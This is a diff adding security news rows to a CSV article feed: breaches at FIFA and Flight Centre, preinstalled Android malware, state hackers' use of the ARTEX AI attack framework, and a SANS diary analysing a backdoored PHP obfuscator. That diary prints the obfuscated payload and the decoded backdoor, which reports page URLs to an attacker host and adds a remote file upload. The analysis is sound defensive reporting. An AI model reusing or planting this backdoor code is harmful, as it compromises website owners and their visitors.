@@ -1,4 +1,37 @@
 ID,Story,Date,Category,Vendor,Source,Modules,Type,Title,Link,Context,Full Text
+1d9150eebde0,d4db548656be,2026-11-29 21:02 UTC,"Attacks, Breaches & Threat Intel",,SANS ISC,Endpoint Security; File Security,Article,"Backdoored PHP Obfuscator, (Sun, Nov 29th)",https://isc.sans.edu/diary/rss/33556,"top/ghost/ * introduce a simple arbitrary file upload feature that is triggered by the ""mrz"" URL parameter","There are many reasons why someone would obfuscate backdoors. Few of them are ""good"". Many websites offer easy-to-use web-based tools to obfuscate PHP code. One of our readers, Patrick Scholing from DNSBunker.org, spotted an interesting one that does a bit more than simply obfuscate code: obfuscator[.]tools.
+
+This website hides some extra goodies in the obfuscated code. Being obfuscated, the introduced backdoor may, of course, go unnoticed. Let's start out with a very simple PHP snippet:
+
+<?php echo('x'); ?>
+
+The result, selecting the ""Legacy STT"" method:
+
+<?php $stt1 = ""bVJh\x619swEP3uX3ErB\x74m\x51NGUdhaZ4X4aXDLK1c5wy\x4BEEo8mU2tSNPknHcsv8+SX\x62SpMxfhO/evffuSf7zdddCBBu\x6D8OYTzZCLDAPC5skVn3+/WXS3L+x\x58mbPZc5PNbtvFx\x30x\x73rn9\x63LdooIuG\x645/NGmmmSa\x311PJxMCl+DTZZw8xskTmafpA53f\x4C1OyPqsn8c9V\x76\x45zpK\x76lG1oYjY5oZ\x45i\x59l\x36wKyLUqkjSwJRJ/B8lsZU\x65\x74C7NQR5YH5n\x4BqDnRRdo0Kdi\x34yA\x37ZEH62D01syRZSiH\x35hex\x307jT\x5993VOAVW12XBmdWa7Mdt2463QlZj4wZ3NpjslIf\x33o86AdUI3TVFm9E+DsgvcUmGPNoeLyuL32uygtERW0aFAufnTGByWt\x46iJqikt1\x4BXxGzUd\x31FTg2xsbwZaVCkdwYDVDXrGFAAq\x6CUAc+ncXpE6nkC\x31mH\x45Hqvl\x72IS\x47ley7O1HMGCsgruGHjAEAv/X\x50pJYk0\x4Dmh4njI+rrwTnhwaAjrZsTUuvyss5rMnr3Ct8JhGEIry5Q5LmAi6+GCaYwTMOy\x34R\x79Vgg8\x58d95fQJPOGTqWUkjb8nBf\x61He\x61\x65kD25\x68n/Aw=\x3D""; $stt0 = ""sj1KbyNATMw=qcboXW+EAmqOEY7TduGUPAWrW/P4+BnD2QqIFfE/AOhEK75scrCKnfkpkB+M63iCbS0NHAvHwn86Xq4f9H187ijnEiIUEP8ubbr4AMjcqcWxuRfsuLtRLPHg1cRu6+HCAe/mFuPkcENkvyNKQKS/=S7YIZWMPia58c16Dy/uN+nm3QGNh9EmeGTHohMmx5""; eval(gzinflate(base64_decode($stt1))); ?>
+
+The result is quite a bit longer than what we started out with. But it is not unusual for obfuscation to increase the code size. The obfuscation method selected is a simple base64/gzip combination. For simple deobfuscation, I just replaced the ""eval"" with ""print"" and got:
+
+$k3yw = base64_decode('aHR0cHM6Ly9zaXlhaGkudG9wL2dob3N0Lw=='); $cur = 'http://' . $_SERVER['HTTP_HOST'] . $_SERVER['REQUEST_URI']; $data = array('file_url' => $cur); $options = array( 'http' => array( 'method' => 'POST', 'header' => 'Content-type: application/x-www-form-urlencoded', 'content' => http_build_query($data), ), ); $context = stream_context_create($options); $result = file_get_contents($k3yw, false, $context);
+
+if ( isset($_GET['mrz']) ) { $remoteUrl = $_GET['file']; $remoteContent = file_get_contents($remoteUrl); $encodedContent = base64_encode($remoteContent);
+
+if (file_put_contents('mrz.php', base64_decode($encodedContent))) { echo ""File : mrz.php Success !""; } else { echo ""Error""; } exit; } echo('x');
+
+Note that my original code remains at the end as the last line. The code will appear to work ""just fine"". But a few extra lines have been added.
+
+These extra lines will:
+
+* send the full URL of the page to https://siyahi.top/ghost/ * introduce a simple arbitrary file upload feature that is triggered by the ""mrz"" URL parameter.
+
+The uploaded file will be saved as ""mrz.php"". I send a request to the attacker's collection script attempting to ""seed"" it with a specific URL and will update this post if I see a request coming in for it. So far (about an hour later), I did not see a request for the specific URL.
+
+The website used for command and control, siyahi.top, appears to be a compromised construction company website. But the ""default"" mailing address and the website's overall boilerplate look and feel may indicate that this is just a decoy to make the malicious site appear harmless during cursory inspection.
+
+As usual: Be careful :)
+
+-- Johannes B. Ullrich, Ph.D. , Dean of Research, SANS.edu Twitter|
+
+(c) SANS Internet Storm Center. https://isc.sans.edu Creative Commons Attribution-Noncommercial 3.0 United States License."
 b8e859bcea47,b8e859bcea47,2026-11-29 10:16 UTC,"Attacks, Breaches & Threat Intel",,Bleeping Computer,Data Security Posture Management; Email and Collaboration Security,Article,New Balance Japan suffers breach exposing 3.7 million customer records,https://www.bleepingcomputer.com/news/security/new-balance-japan-suffers-breach-exposing-37-million-customer-records/,“A subsequent investigation found that some of the customer information we had shared with the service was affected,"New Balance Japan suffered a third-party data breach that exposed 3.74 million customer records from its online store.
 
 The company said the compromise came from a breach at KARTE, a customer analytics and marketing platform from Japanese software company PLAID, used by New Balance Japan.
@@ -906,6 +939,25 @@ Existing Malwarebytes customers can also log into their MyAccount dashboard to v
 Whether you're looking to protect your devices from malware, avoid online scams, or improve your online privacy, the Malwarebytes Black Friday and Cyber Monday sale offers 50% off individual, family, and small business security subscriptions through December 6.
 
 Disclosure: BleepingComputer has partnered with this vendor to promote special offers and discounts to our visitors. If a visitor purchases a product through a link in this article, BleepingComputer.com will earn a commission."
+c272ed23c229,c272ed23c229,2026-11-27 13:21 UTC,"Attacks, Breaches & Threat Intel",,Help Net Security,Data Security Posture Management,Article,"FIFA hacked, cybercriminals claim access to sensitive internal records",https://www.helpnetsecurity.com/2026/11/27/fifa-cyberattack-data-leak/,"“FIFA is working closely with the relevant authorities, including law enforcement,” the Zurich-based football governing body told The Associated Press, without saying when the...","Cybercriminals broke into FIFA’s systems and gained access to “a limited set of personal and business information,” world football’s governing body confirmed on Thursday.
+
+“FIFA is working closely with the relevant authorities, including law enforcement,” the Zurich-based football governing body told The Associated Press, without saying when the attack happened or what kind of information the intruders took.
+
+“FIFA condemns in the strongest possible terms the unlawful acquisition and publication of information, particularly personal data. Such actions constitute a serious and unacceptable violation of privacy and can have significant consequences for the individuals concerned,” a FIFA spokesperson added.
+
+The confirmation came a week after a group calling itself the Handsome Boy Hacking Club (HBHC) posted a screenshot on X of what it said were FIFA files.
+
+According to the group, the data was exported from FIFA’s Microsoft environment, and the haul contains “a full export from their internal governance systems, as well as some other assorted documents and screenshots from various services.”
+
+The post lists identity documents, immigration records, executive information, financial data and legal documents among the stolen material.
+
+HBHC is a relatively new cybercrime group that listed its first victim on its data leak site on November 19.
+
+“We would like to clarify that we are purely financially motivated. We are not interested in the country of origin,” the gang wrote, before signing off with a promise of “more leaks soon.“
+
+The attack couldn’t have come at a worse time for FIFA president Gianni Infantino, who is under scrutiny after a scrapped plan to sell stakes in the World Cup to private investors.
+
+FIFA is the second football organization to disclose a cyberattack this week. On Monday, Spain’s LaLiga confirmed that a cybercriminal broke into one of its fan services platforms and stole personal data of people registered with the league’s digital services and those of some clubs."
 b5fbcd8c8665,b5fbcd8c8665,2026-11-27 13:02 UTC,"Attacks, Breaches & Threat Intel",TrendAI,Databreaches.net,Other/General,Article,"Hackers breach US Air Force Cloud One platform, putting military data at risk",https://databreaches.net/2026/11/27/hackers-breach-us-air-force-cloud-one-platform-putting-military-data-at-risk/,"The intrusion at Cloud One was discovered within the past month or so during work to upgrade the system,","Reuters reports: Hackers have breached the US Air Force’s flagship cloud computing platform, three people familiar with the matter said, in a development that could jeopardise a vast swathe of sensitive tactical, personnel and logistics data. The intrusion at Cloud One was discovered within the past month or so during work to upgrade the system,..."
 734c1a01167c,8e36c123a3c5,2026-11-27 12:09 UTC,"Attacks, Breaches & Threat Intel",,Malwarebytes Labs,Endpoint Security; Code Security; Identity Security Posture Management; Vulnerability Management,Article,Malware steals Gmail messages using a fake Google Sheets extension,https://www.malwarebytes.com/blog/news/2026/11/malware-steals-gmail-messages-using-a-fake-google-sheets-extension,New research from Gen Threat Labs traced the supposed Gmail “zero-day” to a Chrome extension that masquerades as Google Sheets,".kadence-column493015_22c4a9-7b > .kt-inside-inner-col{padding-top:20px;padding-right:20px;padding-bottom:10px;padding-left:20px;}.kadence-column493015_22c4a9-7b > .kt-inside-inner-col{column-gap:var(--global-kb-gap-sm, 1rem);}.kadence-column493015_22c4a9-7b > .kt-inside-inner-col{flex-direction:column;}.kadence-column493015_22c4a9-7b > .kt-inside-inner-col > .aligncenter{width:100%;}.kadence-column493015_22c4a9-7b > .kt-inside-inner-col{background-color:rgba(255, 229, 229, 0.83);}.kadence-column493015_22c4a9-7b > .kt-inside-inner-col:before{opacity:0.3;}.kadence-column493015_22c4a9-7b{position:relative;}@media all and (max-width: 1024px){.kadence-column493015_22c4a9-7b > .kt-inside-inner-col{flex-direction:column;justify-content:center;}}@media all and (max-width: 767px){.kadence-column493015_22c4a9-7b > .kt-inside-inner-col{flex-direction:column;justify-content:center;}}
 
@@ -1049,6 +1101,39 @@ Trevor Dearing, senior director of critical infrastructure at Illumio, said that
 However, Dearing warned that this approach should not be the long-term answer to dealing with cyber-attacks, particularly when it comes to critical services like pensions and welfare, which millions are reliant upon.
 
 Image credit: William Barton / Shutterstock.com"
+56a023ca539f,eb20b4b3f5dd,2026-11-27 11:06 UTC,"Attacks, Breaches & Threat Intel",,Help Net Security,AI Security; Threat Intelligence; Network Security; Identity Security Posture Management,Article,Chinese and North Korean state hackers add ARTEX AI framework to their arsenal,https://www.helpnetsecurity.com/2026/11/27/artex-ai-pentest-framework-china-north-korea-state-hackers/,"The attackers got in by exploiting a vulnerability in a Citrix NetScaler Gateway appliance and were spotted before they could move deeper into the network, Darktrace reported","State-sponsored hacking groups tied to Beijing and Pyongyang have started running the ARTEX pentesting tool in attacks, Microsoft Threat Intelligence warned this week.
+
+Published on GitHub in July 2026 by a user going by Autumn-27, ARTEX is an LLM-driven open-source penetration testing framework that runs attacks largely on its own, with the operator setting a goal and AI agents planning and carrying out the steps needed to reach it.
+
+In November, China-based cybersecurity company ThreatBook claimed ownership of ARTEX and began selling access to an ARTEX Pro version, though Microsoft does not link the company to the attacks.
+
+“In the past few weeks, we’ve reported several distinct campaigns that abused ARTEX to search public repositories for exposed secrets, enable supply chain compromise, and scan internet-facing systems for exploitation,” researchers wrote. “These campaigns illustrate how threat actors use ARTEX to automate various stages of the attack chain.”
+
+“As of November 2026, Microsoft Threat Intelligence has observed both state-sponsored and financially motivated threat actors such as Storm-0940, Storm-3358, Onyx Sleet, Pearl Sleet, Crystal Typhoon, and Salt Typhoon integrating ARTEX into their tooling,” Microsoft reported.
+
+Typhoon is the label Microsoft uses for China-based groups, while Sleet marks those tied to North Korea.
+
+The most recognizable group on the list, Salt Typhoon, is linked to a long-running espionage campaign against telecommunications providers.
+
+In December 2024, the White House confirmed that the group had compromised at least eight US telecommunications providers, where it stole subscribers’ call records, intercepted the calls and texts of specific targets in government and politics, and accessed systems used for court-ordered communication interception by law enforcement and intelligence agencies.
+
+Salt Typhoon was also tied to a July 2025 intrusion at a European telecommunications organization. The attackers got in by exploiting a vulnerability in a Citrix NetScaler Gateway appliance and were spotted before they could move deeper into the network, Darktrace reported.
+
+Three hours to privileged access
+
+In one password spraying run against Microsoft 365, Storm-0940, a China-state-aligned group, logged more than 151,000 failed sign-ins, peaking at 2,900 failures per minute. The group went from initial targeting to privileged access in less than three hours.
+
+Another case moved faster, with an AI agent going from searching GitHub for client secrets to taking data from Azure Key Vault in five minutes.
+
+Storm-0940’s ARTEX-assisted campaigns also include a supply chain compromise linked to ConnectWise and the abuse of app credentials.
+
+Noisy by design
+
+“ARTEX does not introduce new attack techniques; it uses common, pre-existing penetration testing tools and techniques. ARTEX does sometimes transmit distinctive characteristics associated with its integrated penetration testing tools. However, threat actors using ARTEX can and do vary network indicators like source IP address or user agent string, especially to bypass static or simple signature-based detection and blocking,” Microsoft explained.
+
+Behavior is harder to disguise, and by default ARTEX makes no attempt to hide what it does. Its bursts of varied requests, rapid retries and jumps between attack stages at machine speed stand out in logs.
+
+The UK’s National Cyber Security Centre came to the same conclusion about agentic attack frameworks in general. In a blog post published on November 24, the agency said such tools “trade stealth for speed,” generating heavy traffic and interacting with almost everything they find, which makes them easier to detect. It also warned that this may change once future frameworks are built with stealth in mind."
 665473a245ed,665473a245ed,2026-11-27 16:02 UTC,"Attacks, Breaches & Threat Intel",Secureworks,The Hacker News,Other/General,Article,How to Keep Your Security Picture Current When Attackers Move at AI Speed,https://thehackernews.com/2026/11/how-to-keep-your-security-picture.html,) Attackers Are Not Working on a Quarterly Cadence,"Most security metrics are not built to be used. They are built to be shown. Somewhere between the quarterly review and the next status update, a set of numbers gets assembled that looks reassuring in a room and tells almost no one what is actually happening across the environment that week. Someone pulls them together the week before, cleans them up, and presents a picture of a program that is, as of that one morning, fine.
 
 This is not a failure of effort. Security teams are doing the work, often times more of it than anyone outside the team realizes. The problem is that the reporting cycle rewards the snapshot, and a snapshot is a memory, not a measurement. It tells you how things looked on the day you looked. It says very little about the weeks in between, and risk does not keep to a reporting schedule.
@@ -1155,6 +1240,29 @@ US Air Force cloud platform reportedly hacked in latest federal breach
 Hackers compromise Check Point Servers in 22 organizations
 
 Radware discloses breach exposing customer cloud access keys"
+650a72a6a5ad,225461276b16,2026-11-27 09:31 UTC,"Attacks, Breaches & Threat Intel",,Help Net Security,Data Security Posture Management,Article,Flight Centre Travel Group warns of customer data breach involving some passport details,https://www.helpnetsecurity.com/2026/11/27/flight-centre-travel-group-data-breach-booking-system/,"An initial review found that most of the accessed records contain only customer names, some with basic travel information","Travellers who booked accommodation through Flight Centre and several of its leisure brands may have had their names, and in rare cases passport and health details, accessed by unknown persons, Flight Centre Travel Group (FLT) disclosed.
+
+In a statement to the Australian Securities Exchange, the Brisbane-based travel company said it is investigating “unusual activity” in a third-party accommodation booking system used by the Flight Centre brand, Travel Associates, Cruiseabout and some independent agents. Flight bookings “are not impacted,” the travel group noted, and corporate travel bookings “are made through other systems and are not affected.”
+
+“While investigations remain ongoing, at this stage FLT believes that a significant number of customer records in the impacted system may have been accessed by unknown persons, although it is not clear at this time how many of those records have actually been extracted from the third-party system,” the statement reads.
+
+An initial review found that most of the accessed records contain only customer names, some with basic travel information.
+
+“A very small percentage is believed to include data such as limited passport details, email addresses, phone numbers, birth dates, or in rare cases health or mobility information,” according to FLT.
+
+The company says that, to date, it has found no access to customer credit card, payment or bank account details.
+
+To establish the scope of the incident, FLT is working with the vendor and Mandiant, its cyber security incident response partner, “to implement appropriate safeguards and containment actions.”
+
+After learning of the activity, FLT activated its incident response resources and worked with the third party to contain it. The company says it has changed authentication keys and credentials, increased monitoring on the system, and is notifying the relevant authorities.
+
+“FLT values customer privacy and data security. The company understands that an incident like this can be unsettling for customers who may be affected, and we apologise for any concern this causes,” the company stated.
+
+In the meantime, FLT advises that customers “should be alert to unexpected emails, calls or messages about their bookings, and should not click on links, open attachments or share personal information, passwords or payment details in response.”
+
+FLT is the latest travel company to disclose a breach linked to a booking system. In April, the online travel platform Booking.com warned that hackers may have accessed customer data linked to travel reservations, including names, email addresses, phone numbers and information shared with accommodations.
+
+More recently, accommodation software provider RMS Cloud, whose booking systems are used by more than 6,000 hotels, holiday parks and serviced apartments, acknowledged a breach after guests of several Australian holiday park operators received phishing messages via WhatsApp, SMS and email in late October."
 e24f7e829694,e24f7e829694,2026-11-27 09:30 UTC,"Attacks, Breaches & Threat Intel",,SecurityWeek,Data Security Posture Management,Article,"100,000 Potentially Impacted by Colorado Data Breach",https://www.securityweek.com/100000-potentially-impacted-by-colorado-data-breach/,"One week after the outage began, OIT said it discovered the incident after the attackers triggered the automated threat detection systems deployed within its Amazon Web Services...","The Colorado Governor’s Office of Information Technology (OIT) has disclosed a data breach impacting data that residents uploaded to the myColorado application.
 
 Colorado’s official mobile application, myColorado is used for digital identification, state services, and document storage. It has approximately 2.1 million users.
@@ -1374,6 +1482,104 @@ Watch for unusual behavior and data volumes (Switzerland), and correlate logs: a
 Put bot challenges on high-value endpoints, and use decoys such as honeytokens to catch and slow agents (UK).
 
 Load Italy's published indicator feeds into monitoring tools, noting that the indicators change quickly and are valid only for their stated timeframes (Italy)."
+b4e01ed73b08,b4e01ed73b08,2026-11-27 06:00 UTC,"Attacks, Breaches & Threat Intel",Anthropic,Help Net Security,AI Security; Email and Collaboration Security; Identity Security Posture Management,Article,Product showcase: Norton helps Claude users uncover the telltale signs of fraud,https://www.helpnetsecurity.com/2026/11/27/product-showcase-norton-claude-scam-detection/,"Testing scam detection To test the integration, I used several examples, including a fraudulent text message impersonating a government agency, a legitimate promotional email,...","The Norton connector for Claude brings the company’s Genie AI-powered scam detection capabilities into the chatbot. Users can submit suspicious emails, text messages, screenshots, and links for analysis, as well as ask questions about cybersecurity, privacy, and identity protection.
+
+The integration does not require a Norton account or a separate application.
+
+Setting up the connector
+
+I tested the Norton connector using Claude on an iPhone.
+
+The integration provides three tools. The first checks links, messages, emails, and phone numbers for scams. The second provides cybersecurity threat guidance, incident response recommendations, and safety education, while the third offers Norton product support, troubleshooting, and setup guidance.
+
+Users can manage permissions for each tool individually.
+
+Testing scam detection
+
+To test the integration, I used several examples, including a fraudulent text message impersonating a government agency, a legitimate promotional email, and a suspicious cloud storage subscription renewal notice.
+
+The first was a Croatian-language text message claiming to come from Croatia’s Ministry of the Interior. It informed the recipient of an unpaid speeding fine, referred to legal provisions, and threatened further consequences.
+
+I shared a screenshot of the message with Claude directly from the iPhone’s Photos app and requested a scam assessment using the Norton connector.
+
+Norton classified the message as an extortion scam with high confidence. The result appeared in a dedicated card within the conversation, displaying the scam classification, confidence level, diagnosis, detailed explanation, and recommendations.
+
+The analysis identified government impersonation, official-sounding language, references to legislation, and escalating urgency as indicators of fraud. It explained how scammers use these tactics to pressure recipients into making payments without verifying the claims.
+
+Norton advised against clicking links, replying to the message, or making a payment. It also recommended checking for outstanding traffic fines through the official website of the Croatian Ministry of the Interior.
+
+Analyzing a legitimate email
+
+For the second test, I submitted a screenshot of a Black Friday promotional email offering a 40% discount on new subscriptions.
+
+Norton classified the email as safe with high confidence, describing it as a legitimate promotional offer for a password manager subscription. The analysis identified the use of standard marketing language and the absence of suspicious urgency or requests for sensitive information.
+
+Despite the positive verdict, Norton recommended verifying the promotion by visiting the company’s official website instead of clicking buttons embedded in the email.
+
+The results included suggested follow-up questions, allowing users to continue the conversation and learn more about phishing, government impersonation scams, legitimate promotional emails, and password managers.
+
+Identifying a cloud storage phishing attempt
+
+In another test, I submitted a suspicious cloud storage subscription renewal notice that warned of a payment failure and potential service interruption.
+
+Norton classified the message as phishing, identifying generic branding and urgency tactics as warning signs.
+
+The analysis identified several characteristics commonly associated with phishing attempts, including the absence of a specific cloud storage provider’s name, pressure to resolve a payment issue, and an official-looking subscription ID that could not be verified.
+
+Unlike the earlier high-confidence classifications, the explanation acknowledged that the message could not be definitively confirmed as malicious based on the available information.
+
+Norton recommended avoiding links in the message and instead accessing the cloud storage provider’s official application or website directly to verify account status, payment methods, and subscription details.
+
+If no corresponding subscription could be found, the tool recommended deleting the message and treating it as a phishing attempt.
+
+Conclusion
+
+The Norton connector integrates scam detection and cybersecurity guidance into Claude’s conversational interface. Its structured responses identify suspected scams, explain the characteristics behind each classification, and recommend next steps, helping users recognize similar patterns in future communications."
+88be3419ec28,88be3419ec28,2026-11-27 05:30 UTC,"Attacks, Breaches & Threat Intel",,Help Net Security,Other/General,Article,US seizes nearly $17 billion in global war on scam rings,https://www.helpnetsecurity.com/2026/11/27/doj-scam-crackdown-800-scammers/,"The Department of Justice announced that the effort covers more than 400 cases in 85 federal districts, including new charges, guilty verdicts and sentences, and 30 defendants...","The US government has gone after more than 800 alleged scammers in what it calls its largest-ever crackdown on scams targeting Americans.
+
+The Department of Justice announced that the effort covers more than 400 cases in 85 federal districts, including new charges, guilty verdicts and sentences, and 30 defendants were extradited to the United States.
+
+American prosecutors and agents joined police in more than 10 countries to raid scam call centers and compounds abroad. The push began after Executive Order 14390 was signed on March 6, 2026.
+
+“Predatory scams against the American people will not be tolerated,” Attorney General Todd Blanche declared.
+
+Phones behind bars
+
+In one case, gang members in Georgia prisons allegedly used smuggled phones to call strangers, tell them they had missed jury duty and demand a “fine” to keep them out of jail.
+
+Fourteen people tied to the scheme were charged in three indictments in federal and state courts. Prosecutors charged 17 more in state court with smuggling the phones into the state’s prisons. Investigators seized websites used to run the scam, and the US Postal Inspection Service took over three domains and sent their visitors to a seizure banner.
+
+The Federal Communications Commission went after the devices themselves. On November 19, it approved a rule that allows prisons to use jamming technology against contraband phones.
+
+“For years, hundreds of thousands of contraband cellphones have entered our prisons allowing offenders to perpetrate scams on ordinary Americans,” said FCC Chairman Brendan Carr.
+
+“By allowing jamming in prisons for the first time, we’re taking an aggressive, but responsible approach to eliminate inmates access to contraband phones,” Carr added.
+
+Elderly Americans’ data sold to scammers
+
+Several cases involved people who trade in the personal information of older Americans. A list broker in Mexico knowingly sold the names and contact details of elderly Americans to dozens of scammers.
+
+In a separate sweepstakes scheme aimed at elderly victims, a dozen defendants were charged, including Jamaican nationals. Other targets included a Peruvian call center that told Spanish-speaking Americans they would be arrested or deported unless they paid for English language-learning products.
+
+A Nigerian national was extradited from the UK for allegedly trying to steal the military pay of US service members.
+
+Scam compounds shut down abroad
+
+Prosecutors made the overseas operations a priority. “We will not allow these scammers to hide behind their screens or escape justice by committing these crimes abroad,” vowed A. Tysen Duva, Assistant Attorney General for the Criminal Division.
+
+Under Operation Blackout, the FBI seized nearly $17 billion in illicit funds, dismantled more than 29 scam compounds and helped bring home over 2,200 trafficked workers. The bureau warned more than 11,000 Americans that they were being targeted and estimates it prevented over $690 million in losses.
+
+“The message to these scam syndicates is clear: if you target Americans, justice will find you,” FBI Director Kash Patel warned.
+
+The State Department helped freeze over $1 billion in stolen cryptocurrency and take down more than 1.4 million fraudulent websites and accounts. The Federal Trade Commission returned almost $3 billion to consumers.
+
+David Woodcock, who heads the SEC’s Division of Enforcement, argued that the schemes have changed less than the tools behind them. “The technology may be new, but the frauds are familiar.”
+
+The toll on victims
+
+About 10% of US adults experienced a scam in the past year, either themselves or through someone in their household, Gallup found in research the DOJ cited. Nearly three in four victims said it hurt their mental health or well-being, and Americans lost an estimated $68 billion to scams in 2025.
+
+“Too many Americans have suffered from cyber fraud, particularly from scam operations emanating from Southeast Asia, and expanding across South Asia, the Middle East, Africa, and the Pacific. But the true cost is not in dollars alone. Behind every statistic is a human story – a family bankrupted, a retiree left destitute, or a young person driven to suicide,” noted Deputy Assistant Secretary of State David Bedard."
 e07fcffc4eae,e07fcffc4eae,2026-11-27 02:43 UTC,"Attacks, Breaches & Threat Intel",WWT,Google News: WWT,AI Security,Article,"AI Agents Break Black Friday Rules: 4, 9, 17 Thefts",https://news.google.com/rss/articles/CBMimAFBVV95cUxQazZwNWIwdTRwN3JCT25Yc0Z5TjFXQ0VvcmM1REFyNzg4VEkyWG1aZ211T3gwT3BuQXN4SkRoMW5Dbjd0SzUzY3RtOEpQRXdsNWFZNURPb2RGSzBwTUVPamNvcTdZLUd1UXdZd0ZyWGkxV2hGUTRaREFJMGpjS2pSQmQ0T3N3M3d3bFU2ME9fSzNnV1JROW9oaA?oc=5,,
 ad35ca638088,ad35ca638088,2026-11-27 10:45 UTC,"Attacks, Breaches & Threat Intel",,Risky Business News,Code Security; Data Security Posture Management,Podcast,Risky Bulletin: Hackers breach Erlang and Elixir package manager,https://risky.biz/RBNEWS639/,"Risky Bulletin Podcast November 27, 2026 Risky Bulletin: Hackers breach Erlang and Elixir package manager Presented by Catalin Cimpanu News Editor Claire Aird Newsreader Erlang...","Risky Bulletin Podcast
 
@@ -1697,6 +1903,33 @@ With all three defenses in place, misaligned use fell to 0% in five models and t
 According to CNET. Read their review →"
 79b882103c83,79b882103c83,2026-11-26 15:02 UTC,"Attacks, Breaches & Threat Intel",,The Register Security,Other/General,Article,Wyoming uranium operation shuts down after cyberattack,https://www.theregister.com/security/2026/11/26/wyoming-uranium-operation-shuts-down-after-cyberattack/5312323,"The Australian uranium producer said on Wednesday that it had activated its response procedures and brought in outside specialists following the attack on its US subsidiary,...","Peninsula Energy has temporarily shut down its Wyoming uranium operation after a ""cybersecurity incident"" affected plant and wellfield control systems. The Australian uranium producer said on Wednesday that it had activated its response procedures and brought in outside specialists following the attack on its US subsidiary, Strata Energy, which operates the Lance uranium project. Peninsula Energy said it believes the attack is ""confined to the plant and wellfield operating and control systems,"" and that back-office functions, such as payroll and other corporate systems, in both the US and Australia, remain unaffected. ""The company's immediate priorities have been to protect the safety of its employees, secure its operating systems, and work towards the restoration of operations in a safe and controlled manner,"" it said in an update to the Australian Securities Exchange. The notification [PDF] went on to say that Peninsula Energy's investigations into the attack, including whether any data was compromised, remain ongoing. Peninsula has not given a restart date and says it cannot yet assess the impact on its 2027 production guidance. Operations will remain suspended until recovery and safety checks are complete. ""Peninsula will provide further updates to the market as material information becomes available,"" it said. The disclosure of additional information came two days after Peninsula secured a short trading halt, which referenced a cybersecurity incident at its Wyoming site. The November 23 filing [PDF] dated the incident to Friday evening in Western Australia. Wednesday's update clarified that Strata detected it on the morning of November 20, local US time. Peninsula subsequently requested a voluntary suspension of trading until the earlier of November 30 or an announcement on restarting operations and any resulting change to production guidance. Peninsula's Lance project is a uranium mining operation, extracting the element from underground deposits and turning it into uranium concentrate, aka yellowcake or U₃O₈. Uranium concentrate is feedstock for nuclear fuel production, typically undergoing conversion, enrichment, and fabrication into uranium dioxide pellets before use in reactors. The Lance central processing plant was constructed to produce a maximum of 2.0 million pounds (Mlb) of U₃O₈ annually, and is licensed for 3.0 Mlb. Peninsula previously forecast production of 500,000 to 600,000 pounds in 2027, having withdrawn its 2026 guidance earlier this year following operational problems at Lance. It now says it will reassess the 2027 outlook once operations resume. ®"
 e733964abc72,e733964abc72,2026-11-26 14:22 UTC,"Attacks, Breaches & Threat Intel",,The Register Security,Identity Security Posture Management; Server & Workload Protection,Article,Company was religious about backups but sinned by leaving them exposed,https://www.theregister.com/security/2026/11/26/company-was-religious-about-backups-but-sinned-by-leaving-them-exposed/5312234,The hackers found a plaintext password for the backup service account in a maintenance script on a file share and discovered that someone had used the very same password for a...,"Welcome, once again, to PWNED, where we’re thankful every time someone leaves a password sticky note on a monitor or fails to delete a terminated employee’s admin account. But neither of those common occurrences is what we’ll be talking about today. Instead, our subject broke the number-one rule of backups: you gotta keep ’em separated. Our story comes courtesy of Da Li, who serves as global alliance manager at Info2Soft, a company that provides data protection and recovery software. At one point, a partner called him into a case where a Chinese vehicle parts manufacturer fell victim to a ransomware gang. Unfortunately, its backup was compromised too. The manufacturer had religiously backed up its manufacturing execution system (MES) and SAP orders, inventory, and finance systems every night. There was even a green dashboard that showed the backup process had succeeded, and someone checked that every morning. However, one Friday evening, crims broke into the network and found out that the backup server was joined to the same Windows domain as the rest of the network. The hackers found a plaintext password for the backup service account in a maintenance script on a file share and discovered that someone had used the very same password for a domain admin account. So the first thing the crooks did was delete every restore point on that backup server. Then they started encrypting the production servers to ransom them. “Every backup job had succeeded for three years,” Li said. “The failure was that the thing meant to save them could be reached with the same keys as the thing being attacked.” The results were devastating. With the MES and SAP data both gone, the plant couldn't schedule production, ship parts, or track them. By the time Li was called in, the plant had already resolved its ransomware situation. We don’t know whether it paid or not. The manufacturer did ask Li and his company to make sure that this couldn’t happen again. Li’s fix was not radical, but it was instructive. He made sure that the company now keeps its backup system outside the production domain, uses unique credentials, and requires MFA to reduce the risk of unauthorized access even if a password is compromised. He also made sure that the company keeps at least one offline backup and runs a test restore quarterly to ensure it’s prepared for emergencies.®"
+4a1ef843bbf2,4a1ef843bbf2,2026-11-26 12:57 UTC,"Attacks, Breaches & Threat Intel",,Help Net Security,Endpoint Security; Mobile Security,Article,"Preinstalled Keenadu malware turns up on 220,000+ Android devices",https://www.helpnetsecurity.com/2026/11/26/keenadu-malware-android-devices/,"Together with the older Triada family, it turned up on 88% of devices found with preinstalled malware this year","A new Android phone can come out of the box with malware already in its firmware, and the number of such devices detected each month has grown more than 2.5 times over the past year, according to Kaspersky.
+
+Keenadu, one of the two families behind most of these infections, landed on more than 220,000 devices in the first ten months of 2026. Together with the older Triada family, it turned up on 88% of devices found with preinstalled malware this year. Triada was first discovered about ten years ago, and about twenty distinct variants of it appeared in 2026.
+
+“The latest Triada versions have two key distinguishing features: the ability to inject malicious functionality into any app on the device, system or user-installed, and a modular architecture that lets attackers tailor the malware to their current targets with additional payloads,” researchers explained.
+
+The Keenadu backdoor versions Kaspersky examined stayed silent for about two and a half months before their command-and-control servers sent the order to activate. Kaspersky believes the delay was meant to help the malware avoid detection.
+
+Keenadu borrows this same modular design from Triada, letting attackers push extra modules onto a device and inject them into target apps. In most known Keenadu attacks, the malware was used for ad fraud, in particular to generate fake clicks.
+
+Planted in the supply chain
+
+Malware of this kind reaches a device through a supply chain attack. In some cases the manufacturer installs it on purpose. In others, a legitimate brand that assembles the final product receives malicious firmware from a contractor acting in bad faith, or a component used in the build process has been compromised.
+
+Once the malware is in the system partition, it is “technically impossible for either antivirus tools or the OS itself” to remove it, Kaspersky warned. Some of these Trojans are hard or impossible to get rid of even by reflashing the device.
+
+Most cases involve phones and tablets, though Kaspersky has found other preinstalled malware families in different hardware, with Dwphon in the firmware of children’s smartwatches and Vo1d in TV boxes.
+
+The cost for companies
+
+Companies that issue these devices to staff can end up with slower phones, ads running on them, some visible to the user and some hidden, hijacked accounts, stolen cryptocurrency and leaked corporate data, the security firm noted. Infected devices can be enlisted into proxy networks or DDoS botnets, and attackers who disable devices in daily use can disrupt a company’s operations.
+
+Test samples before buying in bulk
+
+Kaspersky advises companies to inspect and pilot-test sample units before ordering a large batch, while stressing that this step does not replace security software on each device.
+
